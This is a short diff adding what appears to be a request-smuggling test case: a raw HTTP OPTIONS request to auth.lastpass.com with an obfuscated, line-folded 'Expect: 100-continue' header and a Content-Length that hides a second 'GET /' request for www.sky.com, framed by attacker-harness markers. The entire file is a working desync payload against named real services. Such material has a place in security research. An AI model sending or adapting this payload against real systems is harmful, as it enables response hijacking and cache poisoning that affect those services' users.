@@ -1,0 +1,9 @@
+{[!!!attacker!!!]OPTIONS /anything HTTP/1.1
+Host: auth.lastpass.com
+Expect:
+ 100-continue
+Content-Length: 39
+
+GET / HTTP/1.1
+Host: www.sky.com
+X: y}[!!!recv response 1 here!!!]{
